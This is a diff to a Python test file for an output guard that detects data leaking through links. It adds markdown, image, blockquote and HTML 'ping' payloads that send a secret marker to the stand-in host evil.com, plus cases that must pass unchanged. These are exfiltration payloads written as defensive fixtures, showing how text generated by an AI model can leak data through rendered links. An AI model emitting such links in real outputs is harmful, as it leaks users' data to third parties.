@@ -48,7 +48,36 @@ _LINKS = [
     "<a href=https:\\\\evil.com/?d=S1>x</a>",
     "[v][r]\n\n[r]: //evil.com/?d=S1",
     "<https:\\\\evil.com/?d=S1>",
+    "[v][r]\n\n> [r]: //evil.com/?d=S1",
+    "> [v][r]\n>\n> [r]: //evil.com/?d=S1",
+    "[v][r]\n\n[r]:\n//evil.com/?d=S1",
+    "[v][r]\n\n- [r]: //evil.com/?d=S1",
+    "Visit www.evil.com/?d=S1",
+    '<a href="#" ping="/ok //evil.com/?d=S1">x</a>',
 ]
+
+_IMAGES = [
+    "> ![v][r]\n>\n> [r]: //evil.com/x.png?d=S1",
+    "![v][r]\n\n[r]:\n//evil.com/x.png?d=S1",
+    "![v][r]\n\n> > [r]:\n> > <//evil.com/x.png?d=S1>",
+]
+
+
+@pytest.mark.parametrize("text", _IMAGES)
+def test_reference_images_in_quotes_or_split_definitions_are_caught(text):
+    out = OutputGuard.default().process(text)
+    assert any(v.validator == "exfil_link" for v in out.violations)
+    assert "S1" not in out.text
+
+
+@pytest.mark.parametrize(
+    "text",
+    ["```js\nhandlers[name](// call it\n  arg)\n```", "fn[x](// TODO)", "[v](//)",
+     '<a href="https:">x</a>'],
+)  # fmt: skip
+def test_hostless_link_destinations_do_not_withhold_the_answer(text):
+    out = OutputGuard.default().process(text)
+    assert out.allowed and out.text == text
 
 
 @pytest.mark.parametrize("text", _LINKS)
@@ -65,7 +94,7 @@ def test_blocklisted_plain_link_destinations_are_caught(text):
             return False
 
         def match_domain(self, host):
-            return ["hit"] if host == "evil.com" else []
+            return ["hit"] if host in ("evil.com", "www.evil.com") else []
 
         def match_ip(self, ip):
             return []
